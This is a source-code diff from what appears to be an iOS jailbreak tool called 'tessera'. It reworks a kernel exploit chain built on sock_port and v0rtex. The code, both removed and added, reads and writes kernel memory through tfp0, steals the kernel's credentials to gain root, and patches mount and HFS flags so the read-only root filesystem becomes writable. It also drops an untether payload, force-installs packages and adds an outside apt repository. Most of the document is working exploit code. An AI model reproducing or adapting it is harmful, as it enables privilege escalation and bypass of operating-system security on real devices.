@@ -242,36 +242,6 @@ static kptr_t root_vnode_mount(task_t tfp0, kptr_t *vnode_out)
 
 #define MNT_ROOTFS_FLAG 0x4000u
 
-static uint32_t find_mnt_op(task_t tfp0, kptr_t kbase, kptr_t mp)
-{
-    uint32_t lo = (uint32_t)kbase, hi = (uint32_t)(kbase + 0x02000000u);
-    uint32_t op = 0, fn = 0;
-    if (kvread32(tfp0, mp + 0x14, &op) == 0 && op >= lo && op < hi &&
-        kvread32(tfp0, op, &fn) == 0 && fn >= lo && fn < hi)
-        return op;
-    for (uint32_t off = 0x10; off < 0x100; off += 4) {
-        op = 0; fn = 0;
-        if (kvread32(tfp0, mp + off, &op) == 0 && op >= lo && op < hi &&
-            kvread32(tfp0, op, &fn) == 0 && fn >= lo && fn < hi)
-            return op;
-    }
-    return 0;
-}
-
-static void probe_path(const char *tag, const char *path, int flags, mode_t mode)
-{
-    errno = 0;
-    int fd = open(path, flags, mode);
-    int e = errno;
-    NSLog(@"TESSERA-PROBE %s %s fd=%d errno=%d", tag, path, fd, e);
-    if (fd >= 0) {
-        if (flags & O_CREAT) { (void)!write(fd, "x", 1); }
-        close(fd);
-        if (flags & O_CREAT) unlink(path);
-    }
-}
-
-
 
 static int patch_mount(task_t tfp0, kptr_t kbase)
 {
@@ -381,419 +351,6 @@ static int remount_rootfs_rw(int force)
     return 0;
 }
 
-static kern_return_t v0_cb(task_t tfp0, kptr_t kbase, void *data)
-{
-    uint32_t magic = 0;
-    mach_vm_size_t outsize = 0;
-    kern_return_t kr = mach_vm_read_overwrite(tfp0, (mach_vm_address_t)kbase, 4,
-                                              (mach_vm_address_t)&magic, &outsize);
-    NSLog(@"TESSERA-CB tfp0=0x%x kbase=0x%x kr=%d magic=0x%x uid=%d euid=%d payload=%u",
-          (unsigned)tfp0, (unsigned)kbase, (int)kr, magic, getuid(), geteuid(), g_len);
-
-    setenv("PATH", "/usr/bin:/bin:/usr/sbin:/sbin", 1);
-    const char *tmp = getenv("TMPDIR");
-    if (!tmp) tmp = "/tmp/";
-    char dir[512];
-    snprintf(dir, sizeof dir, "%stessera", tmp);
-    mkdir(dir, 0755);
-
-    /* Stage 1 never writes kernel text.  On stock the mount bypass the
-       untether's text patch performs is the same branch as "MNT_ROOTFS
-       clear", which is ordinary writable data.  AMFI is left stock here;
-       procyon patches it at the next boot. */
-    uint32_t enf = 0;
-    int stock = (kread32(tfp0, kbase, P_PROC_ENFORCE, &enf) == 0 && enf != 0);
-    NSLog(@"TESSERA-AMFI stock=%d proc_enforce=0x%x (deferred)", stock, (unsigned)enf);
-
-    /* HFS refuses a write-upgrade (EINVAL) on an inconsistent volume unless
-       MNT_ROOTFS is set.  Do a real ro -> rw transition: remount ro (allowed
-       by the stock check when MNT_RDONLY is requested), then upgrade with
-       VROOT cleared so the vfs rootfs check is bypassed while HFS still sees
-       the root mount. */
-    kptr_t rootvnode = 0;
-    kptr_t rootmnt = root_vnode_mount(tfp0, &rootvnode);
-    uint32_t vf = 0, mflags = 0;
-    int havev = (rootvnode && kvread32(tfp0, rootvnode + 0x2c, &vf) == 0);
-    int havem = (rootmnt && kvread32(tfp0, rootmnt + 0x38, &mflags) == 0);
-    const char *rdev = "/dev/disk0s1s1";
-    if (havem && !(mflags & MNT_RDONLY)) {
-        errno = 0;
-        int rr = mount("hfs", "/", MNT_UPDATE | MNT_RDONLY, &rdev);
-        NSLog(@"TESSERA-REMOUNT ro rc=%d errno=%d", rr, errno);
-    }
-    if (havev) kvwrite32(tfp0, rootvnode + 0x2c, vf & ~1u);
-    errno = 0;
-    int rw = mount("hfs", "/", MNT_UPDATE, &rdev);
-    int rwe = errno;
-    if (havev) kvwrite32(tfp0, rootvnode + 0x2c, vf);
-    NSLog(@"TESSERA-REMOUNT rw rc=%d errno=%d vnode=0x%x vf=0x%08x mflags=0x%08x",
-          rw, rwe, (unsigned)rootvnode, (unsigned)vf, (unsigned)mflags);
-    if (rw != 0) rw = -rwe;
-
-    /* Bypass mount(2) entirely: call the HFS mount op through v0rtex's
-       KCALL with MNT_UPDATE set and MNT_ROOTFS intact.  The syscall-only
-       rootfs check is what keeps blocking the upgrade. */
-    uint32_t mnt_op = find_mnt_op(tfp0, kbase, rootmnt);
-    uint32_t hfs_mount = 0;
-    if (mnt_op) kvread32(tfp0, mnt_op, &hfs_mount);
-    kptr_t vctx = v0rtex_kcall(kva_of(kbase, 0x8011307eu), 1, 0, 0, 0, 0, 0, 0);
-    NSLog(@"TESSERA-HFSMOUNT mnt=0x%x op=0x%x fn=0x%x ctx=0x%x flags=0x%08x",
-          (unsigned)rootmnt, (unsigned)mnt_op, (unsigned)hfs_mount, (unsigned)vctx,
-          (unsigned)mflags);
-    if (hfs_mount && vctx) {
-        char margs[256];
-        memset(margs, 0, sizeof margs);
-        *(const char **)margs = "/dev/disk0s1s1";
-        uint32_t nf = (mflags | 0x10000u) & ~1u;   /* MNT_UPDATE, clear RDONLY */
-        kvwrite32(tfp0, rootmnt + 0x38, nf);
-        kptr_t hr = v0rtex_kcall((kptr_t)hfs_mount, (kptr_t)rootmnt, 0,
-                                 (kptr_t)margs, vctx, 0, 0, 0);
-        uint32_t post = (hr == 0) ? (mflags & ~0x10000u & ~1u) : mflags;
-        kvwrite32(tfp0, rootmnt + 0x38, post);
-        NSLog(@"TESSERA-HFSMOUNT r=%d post=0x%08x", (int)hr, (unsigned)post);
-        probe_path("hfsm-write", "/usr/.tessera-probe",
-                   O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    }
-    probe_path("write-root2", "/.tessera-probe", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    probe_path("write-usr2", "/usr/.tessera-probe", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-
-    /* Never touch the payload tars unless the rootfs really accepts writes:
-       extracting only the /var half of procyon disables SpringBoard and
-       leaves the device headless. */
-    if (stock) {
-        errno = 0;
-        int wfd = open("/usr/.tessera-w", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-        int werr = errno;
-        if (wfd >= 0) { close(wfd); unlink("/usr/.tessera-w"); }
-        NSLog(@"TESSERA-ROOTFS-WRITE fd=%d errno=%d", wfd, werr);
-        if (wfd < 0) {
-            NSLog(@"TESSERA-STAGE1-SKIP rootfs read-only; nothing extracted");
-            return KERN_SUCCESS;
-        }
-    }
-    NSLog(@"TESSERA-ROOTFS rw=%d dpkg=%d procyon=%d", rw,
-          access("/usr/bin/dpkg", X_OK), access("/var/root/procyon/stage3.bin", F_OK));
-    probe_path("write-root", "/.tessera-probe", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    probe_path("write-usr", "/usr/.tessera-probe", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    probe_path("write-varroot", "/var/root/.tessera-probe", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    probe_path("read-procyon", "/var/root/procyon/stage3.bin", O_RDONLY, 0);
-    probe_path("read-dpkg", "/usr/bin/dpkg", O_RDONLY, 0);
-
-    if (!g_data || g_len < 8) { NSLog(@"TESSERA-FAIL empty payload"); return KERN_FAILURE; }
-
-    char payload_path[560];
-    snprintf(payload_path, sizeof payload_path, "%s/payload.bin", dir);
-    NSLog(@"TESSERA-PAYLOAD write %u r=%d", g_len, write_all(payload_path, g_data, g_len));
-
-    char paths[NITEMS][640];
-    char stage0_path[640] = {0};
-    char procyon_path[640] = {0};
-    int npaths = 0;
-    /* The tar is far too big for the WebContent payload path (the page dies
-       around PAYLOAD at 6.2 MB).  It is staged over AFC in /var/mobile/Media
-       instead; use it directly and skip the in-page blob entirely. */
-    if (access("/var/mobile/Media/__procyon.tar", R_OK) == 0) {
-        snprintf(procyon_path, sizeof procyon_path, "%s", "/var/mobile/Media/__procyon.tar");
-        NSLog(@"TESSERA-PROCYON staged tar");
-    }
-    size_t off = 0;
-    if (!procyon_path[0]) while (off + 4 <= g_len) {
-        uint32_t nl = le32(g_data + off); off += 4;
-        if (off + nl + 4 > g_len || nl == 0 || nl > 200) { NSLog(@"TESSERA-FAIL bad name len %u", nl); break; }
-        char name[201]; memcpy(name, g_data + off, nl); name[nl] = 0; off += nl;
-        uint32_t dl = le32(g_data + off); off += 4;
-        if (off + dl > g_len) { NSLog(@"TESSERA-FAIL bad data len for %s", name); break; }
-        const unsigned char *body = g_data + off; off += dl;
-        const char *sha = sha_for(name, nl);
-        if (!sha) { NSLog(@"TESSERA-FAIL unknown %s", name); continue; }
-        if (!sha256_ok(body, dl, sha)) { NSLog(@"TESSERA-FAIL sha %s", name); continue; }
-        if (strncmp(name, "com.staturnz.procyon", 20) == 0 &&
-            access("/var/root/procyon/stage3.bin", F_OK) == 0) {
-            NSLog(@"TESSERA-SKIP procyon (untether already staged)");
-            continue;
-        }
-        if (strcmp(name, PROCYON_NAME) == 0) {
-            snprintf(procyon_path, sizeof procyon_path, "%s/%s", dir, name);
-            int wr = write_all(procyon_path, body, dl);
-            NSLog(@"TESSERA-PROCYON file n=%u r=%d", dl, wr);
-            if (wr != 0) procyon_path[0] = 0;
-            continue;
-        }
-        if (strcmp(name, STAGE0_NAME) == 0) {
-            snprintf(stage0_path, sizeof stage0_path, "%s/%s", dir, name);
-            int wr = write_all(stage0_path, body, dl);
-            NSLog(@"TESSERA-STAGE0 file n=%u r=%d", dl, wr);
-            if (wr != 0) stage0_path[0] = 0;
-            continue;
-        }
-        if (npaths >= (int)NITEMS) break;
-        snprintf(paths[npaths], sizeof paths[npaths], "%s/%s", dir, name);
-        int wr = write_all(paths[npaths], body, dl);
-        NSLog(@"TESSERA-DEB %s n=%u r=%d", name, dl, wr);
-        if (wr == 0) npaths++;
-    }
-
-    const char *xdst = "/";
-    if (procyon_path[0] && access("/var/root/procyon/stage3.bin", F_OK) != 0) {
-        int er = extract_tgz(procyon_path, xdst);
-        NSLog(@"TESSERA-STAGE1 extract rc=%d errs=%d procyon=%d loader=%d",
-              er, g_untar_errors, access("/var/root/procyon/stage3.bin", F_OK),
-              access("/usr/libexec/wifiFirmwareLoaderLegacy", F_OK));
-        probe_path("post-procyon", "/var/root/procyon/stage3.bin", O_RDONLY, 0);
-    }
-
-    if (stage0_path[0] && (access("/usr/bin/dpkg", X_OK) != 0 ||
-        access("/var/tmp/tessera/force-stage0", F_OK) == 0)) {
-        NSLog(@"TESSERA-STAGE0 extract start");
-        int er = extract_tgz(stage0_path, xdst);
-        NSLog(@"TESSERA-STAGE0 extract rc=%d errs=%d dpkg=%d", er, g_untar_errors,
-              access("/usr/bin/dpkg", X_OK));
-        probe_path("post-dpkg", "/usr/bin/dpkg", O_RDONLY, 0);
-    } else {
-        NSLog(@"TESSERA-STAGE0 skipped (dpkg=%d)", access("/usr/bin/dpkg", X_OK));
-    }
-
-    if (stock) {
-        /* AMFI is still enforced: exec'ing dpkg would be denied.  Stage 1
-           only needs the untether on disk; procyon patches AMFI at boot. */
-        if (access("/var/root/procyon/stage3.bin", F_OK) == 0)
-            NSLog(@"TESSERA-STAGE1-REBOOT untether staged (stock AMFI); reboot, then run again");
-        else
-            NSLog(@"TESSERA-STAGE1-FAIL untether missing");
-        return KERN_SUCCESS;
-    }
-
-    if (access("/usr/bin/dpkg", X_OK) != 0) {
-        if (access("/var/root/procyon/stage3.bin", F_OK) == 0)
-            NSLog(@"TESSERA-STAGE1-REBOOT untether staged; reboot, then run again");
-        else
-            NSLog(@"TESSERA-STAGE1-FAIL untether missing");
-        return KERN_SUCCESS;
-    }
-
-    if (npaths == 0) { NSLog(@"TESSERA-FAIL no verified debs"); return KERN_FAILURE; }
-
-    char logp[560];
-    snprintf(logp, sizeof logp, "%s/install.log", dir);
-    unlink(logp);
-    char *argv[16];
-    int n = 0;
-    argv[n++] = "/usr/bin/dpkg"; argv[n++] = "-i";
-    argv[n++] = "--force-confdef"; argv[n++] = "--force-confold"; argv[n++] = "--force-depends";
-    for (int i = 0; i < npaths; i++) argv[n++] = paths[i];
-    argv[n] = NULL;
-
-    int st = -1;
-    for (int attempt = 1; attempt <= 3; attempt++) {
-        st = run(argv, logp);
-        NSLog(@"TESSERA-DPKG attempt %d status=%d", attempt, st);
-        if (st == 0) break;
-        sleep(2);
-    }
-
-    const char *src = "deb http://apps.nnx.fyi/repo/ ./\n";
-    mkdir("/etc/apt/sources.list.d", 0755);
-    int fd = open("/etc/apt/sources.list.d/breakfast.list", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    if (fd >= 0) { (void)!write(fd, src, strlen(src)); close(fd); }
-
-    NSLog(@"TESSERA-DONE dpkg=%d apt=%d breakfast=%d", st,
-          access("/usr/bin/apt-get", X_OK),
-          access("/Applications/Breakfast.app/Breakfast", X_OK));
-    return st == 0 ? KERN_SUCCESS : KERN_FAILURE;
-}
-
-/* sock_port exploit entry (test): expect tfp0 + kbase, then a kernel read */
-__attribute__((visibility("default")))
-int tessera_sockport(void)
-{
-    kptr_t kb = 0;
-    NSLog(@"TESSERA-SOCKPORT start");
-    mach_port_t tp = sock_port_get_tfp0(&kb);
-    NSLog(@"TESSERA-SOCKPORT tfp0=0x%x kbase=0x%x", (unsigned)tp, (unsigned)kb);
-    if (tp == MACH_PORT_NULL) return 0x60;
-    init_kernel_memory(tp);
-    uint32_t magic = 0;
-    mach_vm_size_t got = 0;
-    kern_return_t kr = mach_vm_read_overwrite(tp, (mach_vm_address_t)kb, 4,
-                                              (mach_vm_address_t)&magic, &got);
-    NSLog(@"TESSERA-SOCKPORT kr=%d magic=0x%x got=%u", (int)kr, magic, (unsigned)got);
-    return 0x61;
-}
-
-/* Mount + credentials via sock_port's tfp0 (no v0rtex) */
-extern uintptr_t task_self_addr(void);
-__attribute__((visibility("default")))
-int tessera_spmount(void)
-{
-    kptr_t kb = 0;
-    mach_port_t tp = sock_port_get_tfp0(&kb);
-    NSLog(@"TESSERA-SPMOUNT tfp0=0x%x kbase=0x%x", (unsigned)tp, (unsigned)kb);
-    if (tp == MACH_PORT_NULL) return 0x70;
-    init_kernel_memory(tp);
-
-    /* steal the kernel credentials (root + kernel label) the safe way:
-       walk kernel_task's task list and match our pid.  No UAF state. */
-    uint32_t ktask = 0;
-    kvread32(tp, kva_of(kb, 0x80456030u), &ktask);            /* kernel_task global */
-    uint32_t mytask = 0, myproc = 0, kproc = 0, kcred = 0;
-    uint32_t t = ktask;
-    int mypid = getpid();
-    for (int i = 0; i < 2000 && t; i++) {
-        uint32_t next = 0, bsd = 0, pid = 0;
-        if (kvread32(tp, t + 0x18, &next) != 0) break;       /* task->tasks.next */
-        if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
-            kvread32(tp, bsd + 0x8, &pid) == 0 && pid == (uint32_t)mypid) {
-            mytask = t; myproc = bsd; break;
-        }
-        t = next;
-        if (t == ktask) break;
-    }
-    if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
-    if (kproc) kvread32(tp, kproc + 0x98, &kcred);
-    NSLog(@"TESSERA-SPMOUNT creds pid=%d task=0x%x proc=0x%x kcred=0x%x uid=%d",
-          mypid, (unsigned)mytask, (unsigned)myproc, (unsigned)kcred, getuid());
-    if (mytask && myproc && kcred) {
-        kvwrite32(tp, myproc + 0x98, kcred);
-        setuid(0);
-        setgid(0);
-        NSLog(@"TESSERA-SPMOUNT after uid=%d euid=%d", getuid(), geteuid());
-    }
-
-    uint32_t rv = 0, vn = 0, mp = 0, mf = 0, mk = 0;
-    kvread32(tp, kva_of(kb, 0x80456138u), &rv);
-    vn = rv;
-    if (vn) kvread32(tp, vn + 0x84, &mp);
-    if (mp) { kvread32(tp, mp + 0x38, &mf); kvread32(tp, mp + 0x3c, &mk); }
-    NSLog(@"TESSERA-SPMOUNT rootvnode=0x%x mp=0x%x mflag=0x%08x mkern=0x%08x",
-          (unsigned)vn, (unsigned)mp, (unsigned)mf, (unsigned)mk);
-
-    /* find mnt_data by scanning for the hfsmount back-pointer */
-    uint32_t mdata = 0;
-    for (uint32_t off = 0x40; off < 0x400 && mp; off += 4) {
-        uint32_t p = 0, back = 0;
-        if (kvread32(tp, mp + off, &p) != 0 || p < 0x80000000u) continue;
-        kvread32(tp, p + 0x30, &back);
-        if (back == mp) { mdata = p; break; }
-    }
-    uint32_t hf = 0, atrb = 0;
-    if (mdata) { kvread32(tp, mdata, &hf); kvread32(tp, mdata + 0xb8, &atrb); }
-    NSLog(@"TESSERA-SPMOUNT hfs=0x%x hfs_flags=0x%08x vcbAtrb=0x%08x",
-          (unsigned)mdata, (unsigned)hf, (unsigned)atrb);
-
-    const char *dev = "/dev/disk0s1s1";
-    uint32_t mk2 = mk;
-    if (mp) {
-        kvwrite32(tp, mp + 0x38, mf & ~0x4000u);              /* hide MNT_ROOTFS */
-        kvwrite32(tp, mp + 0x3c, mk & ~0x08000000u);          /* clear TYPENAME_OVERRIDE */
-    }
-    errno = 0;
-    int r = mount("hfs", "/", 0x10000u, &dev);
-    int e = errno;
-    uint32_t mf2 = 0;
-    if (mp) { kvread32(tp, mp + 0x38, &mf2); kvread32(tp, mp + 0x3c, &mk2); }
-    NSLog(@"TESSERA-SPMOUNT mount=%d errno=%d mflag=0x%08x mkern=0x%08x",
-          r, e, (unsigned)mf2, (unsigned)mk2);
-    if (mdata) { kvread32(tp, mdata, &hf); kvread32(tp, mdata + 0xb8, &atrb); }
-    NSLog(@"TESSERA-SPMOUNT post hfs_flags=0x%08x vcbAtrb=0x%08x", (unsigned)hf, (unsigned)atrb);
-    if (mp) { kvwrite32(tp, mp + 0x38, mf); kvwrite32(tp, mp + 0x3c, mk); }
-    probe_path("sp-write-usr", "/usr/.tessera-w", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    return 0x71;
-}
-
-/* Credential walk only (sock_port), no mount writes */
-__attribute__((visibility("default")))
-int tessera_spcreds(void)
-{
-    kptr_t kb = 0;
-    mach_port_t tp = sock_port_get_tfp0(&kb);
-    NSLog(@"TESSERA-SPCREDS tfp0=0x%x kbase=0x%x uid=%d pid=%d",
-          (unsigned)tp, (unsigned)kb, getuid(), getpid());
-    if (tp == MACH_PORT_NULL) return 0x80;
-    init_kernel_memory(tp);
-    uint32_t ktask = 0, mytask = 0, myproc = 0, kproc = 0, kcred = 0;
-    kvread32(tp, kva_of(kb, 0x80456030u), &ktask);
-    NSLog(@"TESSERA-SPCREDS kernel_task=0x%x", (unsigned)ktask);
-    uint32_t t = ktask;
-    int mypid = getpid();
-    for (int i = 0; i < 2000 && t; i++) {
-        uint32_t next = 0, bsd = 0, pid = 0;
-        if (kvread32(tp, t + 0x18, &next) != 0) break;
-        if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
-            kvread32(tp, bsd + 0x8, &pid) == 0 && pid == (uint32_t)mypid) {
-            mytask = t; myproc = bsd;
-            NSLog(@"TESSERA-SPCREDS found at iter=%d task=0x%x proc=0x%x", i, (unsigned)t, (unsigned)bsd);
-            break;
-        }
-        t = next;
-        if (t == ktask) break;
-    }
-    if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
-    if (kproc) kvread32(tp, kproc + 0x98, &kcred);
-    NSLog(@"TESSERA-SPCREDS prog ktask=0x%x kproc=0x%x kcred=0x%x mytask=0x%x myproc=0x%x",
-          (unsigned)ktask, (unsigned)kproc, (unsigned)kcred, (unsigned)mytask, (unsigned)myproc);
-    if (mytask && myproc && kcred) {
-        kvwrite32(tp, myproc + 0x98, kcred);
-        setuid(0); setgid(0);
-        NSLog(@"TESSERA-SPCREDS after uid=%d euid=%d", getuid(), geteuid());
-    } else {
-        NSLog(@"TESSERA-SPCREDS skip write (no validated proc)");
-    }
-    return 0x81;
-}
-
-/* Rootfs via data only: creds, find hfsmount, clear ro flags, probe write */
-__attribute__((visibility("default")))
-int tessera_sphfs(void)
-{
-    kptr_t kb = 0;
-    mach_port_t tp = sock_port_get_tfp0(&kb);
-    if (tp == MACH_PORT_NULL) { NSLog(@"TESSERA-SPHFS no tfp0"); return 0x90; }
-    init_kernel_memory(tp);
-    uint32_t ktask = 0, mytask = 0, myproc = 0, kproc = 0, kcred = 0;
-    kvread32(tp, kva_of(kb, 0x80456030u), &ktask);
-    uint32_t t = ktask; int mypid = getpid();
-    for (int i = 0; i < 2000 && t; i++) {
-        uint32_t next = 0, bsd = 0, pid = 0;
-        if (kvread32(tp, t + 0x18, &next) != 0) break;
-        if (kvread32(tp, t + 0x22c, &bsd) == 0 && bsd &&
-            kvread32(tp, bsd + 0x8, &pid) == 0 && pid == (uint32_t)mypid) { mytask = t; myproc = bsd; break; }
-        t = next; if (t == ktask) break;
-    }
-    if (ktask) kvread32(tp, ktask + 0x22c, &kproc);
-    if (kproc) kvread32(tp, kproc + 0x98, &kcred);
-    if (myproc && kcred) { kvwrite32(tp, myproc + 0x98, kcred); setuid(0); setgid(0); }
-    g_tfp0 = tp; g_my_ucred = kcred; g_kernproc = kproc;
-    NSLog(@"TESSERA-SPHFS uid=%d pid=%d proc=0x%x", getuid(), mypid, (unsigned)myproc);
-
-    uint32_t vn = 0, mp = 0, mf = 0, mk = 0;
-    kvread32(tp, kva_of(kb, 0x80456138u), &vn);
-    if (vn) kvread32(tp, vn + 0x84, &mp);
-    if (mp) { kvread32(tp, mp + 0x38, &mf); kvread32(tp, mp + 0x3c, &mk); }
-    NSLog(@"TESSERA-SPHFS mp=0x%x mflag=0x%08x mkern=0x%08x", (unsigned)mp, (unsigned)mf, (unsigned)mk);
-
-    /* find mnt_data: a heap pointer in the mount struct that points back to mp */
-    uint32_t hfs = 0, hoff = 0, backoff = 0;
-    for (uint32_t off = 0x40; off < 0x400 && mp && !hfs; off += 4) {
-        uint32_t p = 0;
-        if (kvread32(tp, mp + off, &p) != 0 || p < 0x80000000u || p > 0xf0000000u) continue;
-        for (uint32_t q = 0; q < 0x100; q += 4) {
-            uint32_t w = 0;
-            if (kvread32(tp, p + q, &w) == 0 && w == mp) { hfs = p; hoff = off; backoff = q; break; }
-        }
-    }
-    uint32_t hf = 0, atrb = 0;
-    if (hfs) { kvread32(tp, hfs, &hf); kvread32(tp, hfs + 0xb8, &atrb); }
-    NSLog(@"TESSERA-SPHFS hfs=0x%x off=0x%x back=0x%x hfs_flags=0x%08x vcbAtrb=0x%08x",
-          (unsigned)hfs, (unsigned)hoff, (unsigned)backoff, (unsigned)hf, (unsigned)atrb);
-
-    if (mp) { kvwrite32(tp, mp + 0x38, mf & ~1u); kvwrite32(tp, mp + 0x3c, mk & ~0x08000000u); }
-    if (hfs) kvwrite32(tp, hfs, hf & ~1u);          /* clear HFS_READ_ONLY */
-    uint32_t mf2 = 0;
-    if (mp) kvread32(tp, mp + 0x38, &mf2);
-    NSLog(@"TESSERA-SPHFS after mflag=0x%08x", (unsigned)mf2);
-    probe_path("sphfs-write", "/usr/.tessera-w", O_CREAT | O_WRONLY | O_TRUNC, 0644);
-    return 0x91;
-}
 
 /* Stock stage 1 on sock_port: root -> rootfs writable (mount data flags)
    -> extract procyon -> reboot.  No v0rtex, no mount(2). */
@@ -1211,7 +768,6 @@ static void tf_probe_journal(mach_port_t tp, uint32_t ks, uint32_t hfsmp,
 }
 
 
-
 /* Journal state, straight from hfs-366.70.1 struct journal (armv7, 8-byte
    locks), reached via hfsmp->jnl (+0x3BC).  Proves whether the transaction
    was committed and whether home-location I/O completed; hfs_header_dirty==0
@@ -1596,7 +1152,11 @@ static int tf_read_journal(mach_port_t tp, uint32_t hfsmp,
                            struct tf_journal_state *s)
 {
     memset(s, 0, sizeof *s);
-    if (kvread32(tp, hfsmp + 0x3bc, &s->J) != 0 || s->J < 0x80000000u) return -1;
+    if (kvread32(tp, hfsmp + 0x3bc, &s->J) != 0 || s->J < 0x80000000u) {
+        /* Journal detached for this boot (report 156): the read stays a
+           diagnostic and reports J=0 instead of failing the commit. */
+        return 0;
+    }
     kvread32(tp, s->J + 0x38, &s->flags);
     kvread32(tp, s->J + 0x40, &s->aborted);
     kvread32(tp, s->J + 0x44, &s->flushing);
@@ -1642,14 +1202,33 @@ static int tf_commit(mach_port_t tp, uint32_t hfsmp, uint32_t ks,
 {
     char l[300];
     struct tf_journal_state a, b;
-    int rr = tf_read_journal(tp, hfsmp, &a);
-    if (rr != 0) {
-        snprintf(l, sizeof l, "journal %s pre-read failed=%d hfsmp=0x%x",
-                 phase, rr, hfsmp);
-        tf_mlog(l);
-        return -1;
-    }
+    /* Journal reads stay as diagnostics; with the journal detached they
+       report J=0 and never fail the commit (report 156). */
+    tf_read_journal(tp, hfsmp, &a);
     tf_journal_state_log(phase, "pre", &a);
+    if (a.J < 0x80000000u) {
+        /* Unjournaled commit path: the journal is structurally dead
+           (end_transaction fails blockmapping through the journal-file
+           VNOPs before any I/O), so it is detached for this boot and the
+           commit goes straight through the no-journal branches that the
+           source confirms inside hfs_flushvolumeheader and hfs_flush.
+           The journal-healthy gate does not apply here.  The volume-header
+           flush keeps the hfs_lock_global bracket the proven journaled
+           path used; hfs_flush(5) takes its own lock (it was called
+           unlocked there). */
+        uint32_t lk = kx_call((ks + 0x8118ec40u) | 1u, hfsmp, 1, 0, 0, 0, 0, 0);
+        uint32_t vh = kx_call((ks + 0x811801c4u) | 1u, hfsmp, 1, 0, 0, 0, 0, 0);
+        uint32_t ul = kx_call((ks + 0x8118eb58u) | 1u, hfsmp, 0, 0, 0, 0, 0, 0);
+        uint32_t fl5 = kx_call((ks + 0x8118f7ccu) | 1u, hfsmp, 5, 0, 0, 0, 0, 0);
+        tf_read_journal(tp, hfsmp, &b);
+        tf_journal_state_log(phase, "post", &b);
+        snprintf(l, sizeof l,
+                 "commit %s: unjournaled lock=%u vh=%u unlock=%u full=%u",
+                 phase, lk, vh, ul, fl5);
+        tf_mlog(l);
+        if (vh != 0 || fl5 != 0) return -2;
+        return 0;
+    }
     if (!tf_journal_healthy(&a)) return -1;
     uint32_t lk = kx_call((ks + 0x8118ec40u) | 1u, hfsmp, 1, 0, 0, 0, 0, 0);
     uint32_t fl1 = kx_call((ks + 0x81167368u) | 1u, a.J, 3, 0, 0, 0, 0, 0);
@@ -1669,12 +1248,7 @@ static int tf_commit(mach_port_t tp, uint32_t hfsmp, uint32_t ks,
     uint32_t fl5 = 0xffffffffu;
     if (fl1 == 0)
         fl5 = kx_call((ks + 0x8118f7ccu) | 1u, hfsmp, 5, 0, 0, 0, 0, 0);
-    rr = tf_read_journal(tp, hfsmp, &b);
-    if (rr != 0) {
-        snprintf(l, sizeof l, "journal %s post-read failed=%d", phase, rr);
-        tf_mlog(l);
-        return -4;
-    }
+    tf_read_journal(tp, hfsmp, &b);
     tf_journal_state_log(phase, "post", &b);
     snprintf(l, sizeof l,
              "commit %s: lock=%u flush=%u vh=%u flush2=%u unlock=%u full=%u flags=0x%x abort=%u whf=%u err=%u cur=0x%x active=0x%x start=0x%x end=0x%x seq=0x%x",
@@ -1697,6 +1271,21 @@ static int tf_write_file(const char *path, const void *buf, size_t len, mode_t m
     if (fchmod(fd, mode) != 0 || fsync(fd) != 0) { int e = -errno; close(fd); return e; }
     if (close(fd) != 0) return -errno;
     return 0;
+}
+
+/* One marker file per phase, before and after every risky step, under the
+   media partition (its journal is healthy, so these survive the reboot and
+   name the death phase on the next AFC read).  The phase name is mirrored
+   into the log.  Marker failure is logged, never fatal. */
+static void tf_mark(const char *phase, const char *when)
+{
+    char l[160], path[192], body[64];
+    mkdir("/var/mobile/Media/tessera-state", 0755);
+    snprintf(path, sizeof path, "/var/mobile/Media/tessera-state/%s.%s", phase, when);
+    snprintf(body, sizeof body, "phase=%s when=%s\n", phase, when);
+    int r = tf_write_file(path, body, strlen(body), 0666);
+    snprintf(l, sizeof l, "phase %s %s mark=%d", phase, when, r);
+    tf_mlog(l);
 }
 
 static int tf_link_is(const char *path, const char *want)
@@ -1742,8 +1331,17 @@ static void tf_extract_log(const char *phase, int rc, int errors_before,
 static int tf_fail(int code, const char *phase)
 {
     char l[180];
-    snprintf(l, sizeof l, "ABORT phase=%s code=%d errno=%d (no reboot)", phase, code, errno);
+    tf_mark(phase, "fail");
+    snprintf(l, sizeof l, "ABORT phase=%s code=%d errno=%d (reboot 0)", phase, code, errno);
     tf_mlog(l);
+    /* Report 156: aborts end with a clean reboot(0) - the data volume
+       unmounts normally, so the markers, the log and the half-done state
+       are exactly what the next boot reads.  reboot(4) is reserved for the
+       fully verified success path. */
+    kx_term();
+    sleep(1);
+    reboot(0);
+    while (1) sleep(1);
     return code;
 }
 
@@ -1751,12 +1349,15 @@ __attribute__((visibility("default")))
 int tessera_run(unsigned char *data, unsigned len)
 {
     tf_mlog("phase entry: begin");
+    tf_mark("entry", "pre");
     g_data = data; g_len = len;
     uint32_t kb = 0, mp = 0, hfsmp = 0;
+    tf_mark("root", "pre");
     mach_port_t tp = tf_root(&kb, &mp);
     if (tp == MACH_PORT_NULL) return tf_fail(-1, "root-tfp0");
     if (!mp) return tf_fail(-2, "root-mount");
     if (getuid() != 0 || geteuid() != 0) return tf_fail(-3, "root-credentials");
+    tf_mark("root", "post");
     tf_mlog("phase root: tfp0, kernel credentials, and root mount verified");
 
     const char *tmp = getenv("TMPDIR");
@@ -1764,11 +1365,14 @@ int tessera_run(unsigned char *data, unsigned len)
     char dir[512];
     snprintf(dir, sizeof dir, "%stessera", tmp);
     if (mkdir(dir, 0755) != 0 && errno != EEXIST) return tf_fail(-2, "stage-mkdir");
+    tf_mark("stage", "pre");
     struct tf_stage st;
     int r = tf_stage_payload(dir, &st);
     if (r != 0) return tf_fail(r, "stage-payload");
+    tf_mark("stage", "post");
     tf_mlog("phase stage: all payload files verified");
 
+    tf_mark("mount", "pre");
     r = tf_mount_upgrade(tp, kb, mp, &hfsmp);
     if (r != 0) return tf_fail(r, "mount-upgrade");
     uint32_t sig = 0, J = 0;
@@ -1782,26 +1386,48 @@ int tessera_run(unsigned char *data, unsigned len)
     }
